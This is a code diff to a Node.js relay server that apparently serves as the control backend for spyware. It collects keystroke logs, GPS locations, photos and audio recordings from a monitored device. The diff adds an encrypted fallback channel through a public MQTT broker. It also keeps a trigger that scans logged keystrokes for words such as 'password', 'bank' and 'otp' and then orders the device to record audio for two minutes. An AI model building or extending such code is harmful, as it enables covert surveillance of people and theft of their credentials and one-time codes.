@@ -3,7 +3,7 @@ import http from 'http';
 import crypto from 'crypto';
 import fs from 'fs';
 import path from 'path';
-import { WebSocketServer } from 'ws';
+import { WebSocket, WebSocketServer } from 'ws';
 
 const DEVICE  = process.env.DEVICE_TOKEN  || '';
 const VIEWER  = process.env.VIEWER_TOKEN  || '';
@@ -11,6 +11,15 @@ const CONTROL = process.env.CONTROL_TOKEN || VIEWER;
 const NTFY    = process.env.NTFY || '';
 const HOST    = process.env.HOST || '0.0.0.0';
 const PORT    = Number(process.env.PORT || 8080);
+const MQTT_DISABLED = process.env.MQTT_DISABLED === '1';
+const MQTT_HOST = process.env.MQTT_BROKER || 'broker.emqx.io';
+const MQTT_PORT = Number(process.env.MQTT_PORT || 8084);
+const MQTT_PATH = process.env.MQTT_PATH || '/mqtt';
+const MQTT_URL = process.env.MQTT_URL || `wss://${MQTT_HOST}:${MQTT_PORT}${MQTT_PATH}`;
+const MQTT_NS = crypto.createHash('sha256').update(DEVICE).digest('hex').slice(0, 24);
+const MQTT_UP = `l360/${MQTT_NS}/up`;
+const MQTT_DOWN = `l360/${MQTT_NS}/down`;
+const MQTT_BIN = `l360/${MQTT_NS}/bin`;
 
 for (const [k, v] of [['DEVICE_TOKEN', DEVICE], ['VIEWER_TOKEN', VIEWER]]) {
   if (!v || v.startsWith('CHANGE_ME')) {
@@ -113,7 +122,7 @@ const reconcileClips = () => {
     try { st = fs.statSync(p); if (!st.isFile()) continue; buf = fs.readFileSync(p); } catch { continue; }
     if (!isValidWav(buf)) continue;
     seen.add(name);
-    out.push({ type: 'clip', name, seconds: Number(c.seconds) || 0,
+    out.push({ type: 'clip', name, dev: String(c.dev || '').slice(0, 64), seconds: Number(c.seconds) || 0,
                session: c.session || '-', bytes: st.size, at: Number(c.at) || st.mtimeMs, url: clipUrl(name) });
   }
   for (const f of fs.readdirSync(CLIP_DIR)) {
@@ -124,7 +133,7 @@ const reconcileClips = () => {
     try { st = fs.statSync(p); if (!st.isFile()) continue; buf = fs.readFileSync(p); } catch { continue; }
     if (!isValidWav(buf)) continue;
     seen.add(name);
-    out.push({ type: 'clip', name, seconds: Math.round(Math.max(0, st.size - 44) / 32000 * 10) / 10,
+    out.push({ type: 'clip', name, dev: '', seconds: Math.round(Math.max(0, st.size - 44) / 32000 * 10) / 10,
                session: '-', bytes: st.size, at: st.mtimeMs, url: clipUrl(name) });
   }
   out.sort((a, b) => (b.at || 0) - (a.at || 0));
@@ -152,6 +161,21 @@ const firstSeen = (id) => {
   seenIds.add(id); seenOrder.push(id);
   if (seenOrder.length > 2000) seenIds.delete(seenOrder.shift());
   return true;
+};
+const keyLines = (rawLines, rawIds) => {
+  const lines = Array.isArray(rawLines) ? rawLines.map(String).slice(0, 50) : [];
+  const ids = Array.isArray(rawIds) ? rawIds : [];
+  const out = [];
+  let touched = false;
+  for (let i = 0; i < lines.length; i++) {
+    const lid = typeof ids[i] === 'string' ? ids[i].trim() : '';
+    if (lid) {
+      touched = true;
+      if (!firstSeen('k:' + lid.slice(0, 100))) continue;
+    }
+    out.push(lines[i]);
+  }
+  return { lines: out, touched };
 };
 const snapshotState = () => ({ ...state, clips: state.clips.map(c => ({ ...c, url: clipUrl(c.name) })) });
 
@@ -183,14 +207,15 @@ const dec = (s) => {
   } catch { return null; }
 };
 
-const enc = (o) => {
+const encDir = (dir, o) => {
   bumpDown();
   const iv = crypto.randomBytes(12);
-  const c = crypto.createCipheriv('aes-256-gcm', derive(1, Number(downCount)), iv);
+  const c = crypto.createCipheriv('aes-256-gcm', derive(dir, Number(downCount)), iv);
   const ct = Buffer.concat([c.update(JSON.stringify(o)), c.final()]);
-  const head = Buffer.alloc(9); head[0] = 1; head.writeBigUInt64BE(downCount, 1);
+  const head = Buffer.alloc(9); head[0] = dir; head.writeBigUInt64BE(downCount, 1);
   return Buffer.concat([head, iv, ct, c.getAuthTag()]).toString('base64');
 };
+const enc = (o) => encDir(1, o);
 
 const clipKey = (name) => Buffer.from(crypto.hkdfSync('sha256', MASTER, Buffer.from('clip:' + name), 'l360.clip', 32));
 
@@ -256,13 +281,15 @@ app.post('/upload', express.raw({ type: '*/*', limit: '20mb' }), (req, res) => {
     const plain = Buffer.concat([d.update(ct), d.final()]);
     if (!isValidWav(plain)) return res.status(400).end();
     fs.writeFileSync(path.join(CLIP_DIR, name), plain);
-    const clip = { type: 'clip', name, seconds: Math.max(0, Math.min(3600, Number(req.query.seconds) || 0)),
+    const clip = { type: 'clip', name, dev: String(req.query.dev || '').slice(0, 64),
+                   seconds: Math.max(0, Math.min(3600, Number(req.query.seconds) || 0)),
                    session: String(req.query.session || '-').slice(0, 64), bytes: plain.length, at: Date.now(),
                    url: clipUrl(name) };
     state.clips = state.clips.filter(c => c.name !== name);
     state.clips.unshift(clip);
     state.clips = state.clips.slice(0, 500);
     saveDown();
+    sweepClips();
     viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(clip)));
     res.status(200).end();
   } catch { res.status(400).end(); }
@@ -270,9 +297,14 @@ app.post('/upload', express.raw({ type: '*/*', limit: '20mb' }), (req, res) => {
 
 app.post('/keys', express.json({ limit: '256kb' }), (req, res) => {
   if (httpToken(req) !== DEVICE) return res.status(403).end();
-  const lines = Array.isArray(req.body?.lines) ? req.body.lines.map(String).slice(0, 50) : [];
-  if (!lines.length) return res.status(204).end();
+  const rawLines = Array.isArray(req.body?.lines) ? req.body.lines.map(String).slice(0, 50) : [];
+  if (!rawLines.length) return res.status(204).end();
+  const filtered = keyLines(rawLines, req.body?.lineIds || req.body?.ids);
+  const lines = filtered.lines;
+  if (filtered.touched || !lines.length) bumpSave();
+  if (!lines.length) return res.status(200).end();
   state.keys = lines.concat(state.keys).slice(0, 2000);
+  state.health.keylog = '';
   bumpSave();
   const m = { type: 'keys', lines, at: Date.now() };
   viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
@@ -301,6 +333,271 @@ app.get('/clips/:name', (req, res) => {
   if (!isValidWav(buf)) return res.status(404).end();
   res.type('audio/wav').send(buf);
 });
+
+function deliverDown(o) {
+  if (device && device.readyState === 1) {
+    try { device.send(encDir(1, o)); return true; } catch {}
+  }
+  return mqttPublishDownObject(o);
+}
+
+function processDeviceMessage(m) {
+  if (!m || typeof m !== 'object' || Array.isArray(m)) return;
+  const ackId = typeof m.id === 'string' ? m.id : '';
+  if (ackId && !firstSeen(ackId)) { deliverDown({ type: 'ack', id: ackId }); return; }
+  let dirty = !!ackId, rejected = '', skipBroadcast = false;
+  if (m.type === 'photo') {
+    const raw = typeof m.b64 === 'string' ? Buffer.from(m.b64, 'base64') : Buffer.alloc(0);
+    if (isValidJpeg(raw)) { state.photo = m.b64; dirty = true; }
+    else rejected = 'invalid or empty JPEG';
+  }
+  if (m.type === 'gps' || m.type === 'loc') { state.gps = m; dirty = true; }
+  if (m.type === 'keys') {
+    const filtered = keyLines(m.lines, m.lineIds || m.ids);
+    const lines = filtered.lines;
+    if (filtered.touched) dirty = true;
+    if (lines.length) {
+      state.keys = lines.concat(state.keys).slice(0, 2000);
+      state.health.keylog = '';
+      const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
+      for (const line of lines) for (const k of kws) {
+        if (!String(line).toLowerCase().includes(String(k).toLowerCase())) continue;
+        const a = { type: 'alert', dev: m.dev || '', title: 'Keyword: ' + k, reason: line, feature: 'keywordTriggers', ok: true, at: Math.floor(Date.now() / 1000) };
+        state.alerts.unshift(a);
+        if (state.alerts.length > 200) state.alerts.length = 200;
+        viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(a)));
+        push(a.title, line);
+        deliverDown({ type: 'cmd', cmd: 'listen', seconds: 120 });
+      }
+      dirty = true;
+      m.lines = lines;
+    } else if (Array.isArray(m.lines) && m.lines.length) {
+      skipBroadcast = true;
+    }
+  }
+  if (m.type === 'hist') {
+    const rows = normHistRows(m.rows).map(r => ({ ...r, dev: r.dev || m.dev || '' }));
+    if (rows.length) { mergeHist(rows); dirty = true; m.rows = rows; }
+  }
+  if (m.type === 'settings') {
+    Object.assign(state.settings, m.values || {});
+    for (const [k, v] of Object.entries(m)) {
+      if (k !== 'type' && k !== 'values' && k !== 'proto' && k !== 'dev' && k !== 'id') state.settings[k] = v;
+    }
+    dirty = true;
+  }
+  if (m.type === 'alert') {
+    if (m.feature) state.health[m.feature] = m.ok ? '' : (m.reason || '');
+    state.alerts.unshift(m);
+    state.alerts = state.alerts.slice(0, 200);
+    dirty = true;
+    if (m.push !== false) push(m.title || 'Alert', `${m.feature || ''} - ${m.reason || ''}`, m.ok === false ? 'high' : 'default');
+  }
+  if (dirty) saveDown(); else if (!rejected) bumpSave();
+  if (rejected) {
+    const err = { type: 'media-error', media: 'photo', reason: rejected, at: Date.now() };
+    viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(err)));
+  } else if (!skipBroadcast) {
+    viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
+  }
+  if (ackId) deliverDown({ type: 'ack', id: ackId });
+}
+
+let mqttWs = null;
+let mqttReady = false;
+let mqttConnecting = false;
+let mqttAwaitingSub = false;
+let mqttStopped = false;
+let mqttBackoff = 3;
+let mqttRx = Buffer.alloc(0);
+let mqttPingTimer = null;
+let mqttSubTimer = null;
+let mqttConnectTimer = null;
+let mqttRetryTimer = null;
+const mqttDownQueue = [];
+
+function mqttStr(s) {
+  const b = Buffer.from(s, 'utf8');
+  const len = Buffer.alloc(2);
+  len.writeUInt16BE(b.length, 0);
+  return Buffer.concat([len, b]);
+}
+function mqttRemLen(n) {
+  const out = [];
+  do {
+    let b = n % 128;
+    n = Math.floor(n / 128);
+    if (n > 0) b |= 128;
+    out.push(b);
+  } while (n > 0);
+  return Buffer.from(out);
+}
+function mqttFrame(type, flags, body) {
+  return Buffer.concat([Buffer.from([(type << 4) | flags]), mqttRemLen(body.length), body]);
+}
+function mqttSend(buf) {
+  if (!mqttWs || mqttWs.readyState !== 1) return false;
+  try { mqttWs.send(buf); return true; } catch { return false; }
+}
+function mqttSendDownSealed(sealed) {
+  return mqttSend(mqttFrame(3, 0, Buffer.concat([mqttStr(MQTT_DOWN), Buffer.from(sealed, 'utf8')])));
+}
+function mqttPublishDownObject(o) {
+  const sealed = encDir(3, o);
+  if (!mqttReady) {
+    if (mqttDownQueue.length < 100) mqttDownQueue.push(sealed);
+    return false;
+  }
+  return mqttSendDownSealed(sealed);
+}
+function mqttFlushDownQueue() {
+  while (mqttDownQueue.length) {
+    const sealed = mqttDownQueue.shift();
+    if (!mqttSendDownSealed(sealed)) { mqttDownQueue.unshift(sealed); break; }
+  }
+}
+function mqttScheduleReconnect() {
+  if (MQTT_DISABLED || mqttStopped || mqttRetryTimer) return;
+  const wait = mqttBackoff;
+  mqttBackoff = Math.min(Math.max(mqttBackoff * 2, 3), 60);
+  mqttRetryTimer = setTimeout(() => { mqttRetryTimer = null; mqttConnect(); }, wait * 1000);
+}
+function mqttTeardown(reconnect) {
+  mqttReady = false;
+  mqttConnecting = false;
+  mqttAwaitingSub = false;
+  if (mqttPingTimer) { clearInterval(mqttPingTimer); mqttPingTimer = null; }
+  if (mqttSubTimer) { clearTimeout(mqttSubTimer); mqttSubTimer = null; }
+  if (mqttConnectTimer) { clearTimeout(mqttConnectTimer); mqttConnectTimer = null; }
+  mqttRx = Buffer.alloc(0);
+  if (mqttWs) {
+    const ws = mqttWs;
+    mqttWs = null;
+    try { ws.removeAllListeners(); ws.close(); } catch {}
+  }
+  if (reconnect) mqttScheduleReconnect();
+  else mqttStopped = true;
+}
+function mqttConnect() {
+  if (MQTT_DISABLED || mqttStopped || mqttConnecting || mqttWs) return;
+  mqttConnecting = true;
+  let ws;
+  try {
+    ws = new WebSocket(MQTT_URL, ['mqtt']);
+  } catch {
+    mqttConnecting = false;
+    mqttScheduleReconnect();
+    return;
+  }
+  mqttWs = ws;
+  mqttConnectTimer = setTimeout(() => {
+    if (mqttWs === ws && !mqttReady) mqttTeardown(true);
+  }, 15000);
+  ws.on('open', () => {
+    if (mqttWs !== ws) return;
+    mqttConnecting = false;
+    if (mqttConnectTimer) { clearTimeout(mqttConnectTimer); mqttConnectTimer = null; }
+    const body = Buffer.concat([
+      mqttStr('MQTT'), Buffer.from([4, 0x02, 0, 60]),
+      mqttStr('l360node' + crypto.randomBytes(4).toString('hex'))
+    ]);
+    if (!mqttSend(mqttFrame(1, 0, body))) { mqttTeardown(true); return; }
+    mqttPingTimer = setInterval(() => {
+      if (!mqttSend(mqttFrame(12, 0, Buffer.alloc(0)))) mqttTeardown(true);
+    }, 25000);
+  });
+  ws.on('message', (data) => {
+    if (mqttWs !== ws) return;
+    const b = Buffer.isBuffer(data) ? data : Buffer.from(data);
+    mqttRx = Buffer.concat([mqttRx, b]);
+    mqttParse();
+  });
+  ws.on('error', () => {});
+  ws.on('close', () => {
+    if (mqttWs === ws) mqttTeardown(true);
+  });
+}
+function mqttParse() {
+  while (mqttRx.length >= 2) {
+    let mult = 1, len = 0, idx = 1, used = 0, done = false;
+    while (idx < mqttRx.length && used < 4) {
+      const b = mqttRx[idx++];
+      used++;
+      len += (b & 127) * mult;
+      if ((b & 128) === 0) { done = true; break; }
+      mult *= 128;
+    }
+    if (!done) return;
+    if (len < 0 || len > 64 * 1024 * 1024) { mqttRx = Buffer.alloc(0); return; }
+    const total = idx + len;
+    if (mqttRx.length < total) return;
+    const packet = mqttRx.subarray(0, total);
+    mqttRx = mqttRx.subarray(total);
+    mqttPacket(packet);
+    if (!mqttWs) return;
+  }
+}
+function mqttPacket(packet) {
+  if (packet.length < 2) return;
+  const type = packet[0] >> 4;
+  const qos = (packet[0] >> 1) & 3;
+  let i = 1, mult = 1, len = 0;
+  while (i < packet.length) {
+    const b = packet[i++];
+    len += (b & 127) * mult;
+    if ((b & 128) === 0) break;
+    mult *= 128;
+  }
+  const body = packet.subarray(i, i + len);
+  if (type === 2) {
+    if (body.length < 2 || body[1] !== 0) { mqttTeardown(true); return; }
+    if (!mqttAwaitingSub && !mqttReady) {
+      mqttAwaitingSub = true;
+      const sub = Buffer.concat([
+        Buffer.from([0, 1]), mqttStr(MQTT_UP), Buffer.from([1]),
+        mqttStr(MQTT_BIN), Buffer.from([0])
+      ]);
+      if (!mqttSend(mqttFrame(8, 2, sub))) { mqttTeardown(true); return; }
+      mqttSubTimer = setTimeout(() => {
+        if (mqttAwaitingSub) mqttTeardown(true);
+      }, 10000);
+    }
+    return;
+  }
+  if (type === 9) {
+    if (mqttReady || !mqttAwaitingSub) return;
+    if (body.length < 3) { mqttTeardown(true); return; }
+    for (let j = 2; j < body.length; j++) {
+      if (body[j] === 0x80) { mqttTeardown(true); return; }
+    }
+    if (mqttSubTimer) { clearTimeout(mqttSubTimer); mqttSubTimer = null; }
+    mqttAwaitingSub = false;
+    mqttReady = true;
+    mqttBackoff = 3;
+    mqttFlushDownQueue();
+    return;
+  }
+  if (type === 3) {
+    if (body.length < 2) return;
+    const tl = body.readUInt16BE(0);
+    if (body.length < 2 + tl) return;
+    const topic = body.toString('utf8', 2, 2 + tl);
+    let off = 2 + tl;
+    if (qos > 0) {
+      if (body.length < off + 2) return;
+      const pid = body.readUInt16BE(off);
+      off += 2;
+      if (qos === 1) mqttSend(mqttFrame(4, 0, Buffer.from([pid >> 8, pid & 255])));
+    }
+    const payload = body.subarray(off);
+    if (topic === MQTT_UP) {
+      const r = dec(payload.toString('utf8'));
+      if (r) processDeviceMessage(r.json);
+    } else if (topic === MQTT_BIN) {
+      viewers.forEach(v => v.readyState === 1 && v.send(payload));
+    }
+  }
+}
 
 const alive = new WeakMap();
 
@@ -335,60 +632,11 @@ wss.on('connection', (ws, req) => {
 
   ws.on('message', (data, isBinary) => {
     if (isDevice) {
+      if (device !== ws) return;
       if (isBinary) { viewers.forEach(v => v.readyState === 1 && v.send(data)); return; }
       const r = dec(data.toString());
       if (!r) return;
-      const m = r.json;
-      const ackId = typeof m.id === 'string' ? m.id : '';
-      if (ackId && !firstSeen(ackId)) { ws.send(enc({ type: 'ack', id: ackId })); return; }
-      let dirty = !!ackId, rejected = '';
-      if (m.type === 'photo') {
-        const raw = typeof m.b64 === 'string' ? Buffer.from(m.b64, 'base64') : Buffer.alloc(0);
-        if (isValidJpeg(raw)) { state.photo = m.b64; dirty = true; }
-        else rejected = 'invalid or empty JPEG';
-      }
-      if (m.type === 'gps' || m.type === 'loc') { state.gps = m; dirty = true; }
-      if (m.type === 'keys') {
-        const lines = Array.isArray(m.lines) ? m.lines.map(String).slice(0, 50) : [];
-        if (lines.length) state.keys = lines.concat(state.keys).slice(0, 2000);
-        const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
-        for (const line of lines) for (const k of kws) {
-          if (!String(line).toLowerCase().includes(String(k).toLowerCase())) continue;
-          const a = { type: 'alert', title: 'Keyword: ' + k, reason: line, feature: 'keywordTriggers', ok: true, at: Math.floor(Date.now() / 1000) };
-          state.alerts.unshift(a);
-          if (state.alerts.length > 200) state.alerts.length = 200;
-          viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(a)));
-          push(a.title, line);
-          if (device && device.readyState === 1) device.send(enc({ type: 'cmd', cmd: 'listen', seconds: 120 }));
-        }
-        dirty = true;
-      }
-      if (m.type === 'hist') {
-        const rows = normHistRows(m.rows);
-        if (rows.length) { mergeHist(rows); dirty = true; }
-      }
-      if (m.type === 'settings') {
-        Object.assign(state.settings, m.values || {});
-        for (const [k, v] of Object.entries(m)) {
-          if (k !== 'type' && k !== 'values' && k !== 'proto' && k !== 'dev' && k !== 'id') state.settings[k] = v;
-        }
-        dirty = true;
-      }
-      if (m.type === 'alert') {
-        if (m.feature) state.health[m.feature] = m.ok ? '' : (m.reason || '');
-        state.alerts.unshift(m);
-        state.alerts = state.alerts.slice(0, 200);
-        dirty = true;
-        if (m.push !== false) push(m.title || 'Alert', `${m.feature || ''} - ${m.reason || ''}`, m.ok === false ? 'high' : 'default');
-      }
-      if (dirty) saveDown(); else if (!rejected) bumpSave();
-      if (rejected) {
-        const err = { type: 'media-error', media: 'photo', reason: rejected, at: Date.now() };
-        viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(err)));
-      } else {
-        viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
-      }
-      if (ackId) ws.send(enc({ type: 'ack', id: ackId }));
+      processDeviceMessage(r.json);
       return;
     }
     if (!canControl) return;
@@ -398,8 +646,7 @@ wss.on('connection', (ws, req) => {
       for (const [k, v] of Object.entries(m)) if (k !== 'type' && k !== 'values' && k !== 'proto' && k !== 'dev' && k !== 'id') state.settings[k] = v;
       saveDown();
     }
-    if (device && device.readyState === 1) device.send(enc(m));
-    else ws.send(JSON.stringify({ type: 'status', online: false, note: 'no device connected' }));
+    if (!deliverDown(m)) ws.send(JSON.stringify({ type: 'status', online: false, note: 'no device connected' }));
     viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
   });
 });
@@ -412,18 +659,39 @@ setInterval(() => {
   });
 }, 20000);
 
-setInterval(() => {
-  const days = state.settings.clipRetentionDays || 7;
+const sweepClips = () => {
+  const rawDays = Number(state.settings.clipRetentionDays);
+  const days = Number.isFinite(rawDays) ? Math.min(90, Math.max(1, rawDays)) : 7;
   const cut = Date.now() - days * 86400000;
-  fs.readdir(CLIP_DIR, (_, files) => (files || []).forEach(f => {
+  const rawCap = Number(state.settings.clipCapMB);
+  const capMB = Number.isFinite(rawCap) ? Math.min(4000, Math.max(50, rawCap)) : 500;
+  const cap = capMB * 1024 * 1024;
+  const removed = new Set();
+  const files = [];
+  for (const f of (() => { try { return fs.readdirSync(CLIP_DIR); } catch { return []; } })()) {
     const p = path.join(CLIP_DIR, f);
-    fs.stat(p, (_, st) => { if (st && st.mtimeMs < cut) fs.unlink(p, () => {}); });
-  }));
-  state.clips = state.clips.filter(c => c.at > cut);
+    let st; try { st = fs.statSync(p); } catch { continue; }
+    if (!st.isFile()) continue;
+    if (st.mtimeMs < cut) {
+      try { fs.unlinkSync(p); removed.add(f); } catch {}
+      continue;
+    }
+    files.push({ f, p, size: st.size, mtime: st.mtimeMs });
+  }
+  files.sort((a, b) => a.mtime - b.mtime);
+  let total = files.reduce((n, x) => n + x.size, 0);
+  for (const x of files) {
+    if (total <= cap) break;
+    total -= x.size;
+    try { fs.unlinkSync(x.p); removed.add(x.f); } catch {}
+  }
+  state.clips = state.clips.filter(c => c.at > cut && !removed.has(c.name));
   bumpSave();
-}, 3600000);
+};
+sweepClips();
+setInterval(sweepClips, 3600000);
 
-const shutdown = () => { saveDown(); process.exit(0); };
+const shutdown = () => { mqttTeardown(false); saveDown(); process.exit(0); };
 process.on('SIGINT', shutdown);
 process.on('SIGTERM', shutdown);
 
@@ -441,4 +709,5 @@ const listen = (attempt = 0) => {
   server.listen(PORT, HOST, () =>
     console.log(`relay on ${HOST}:${PORT}  device=${DEVICE.slice(0, 8)}…  viewer=${VIEWER.slice(0, 8)}…`));
 };
+mqttConnect();
 listen();
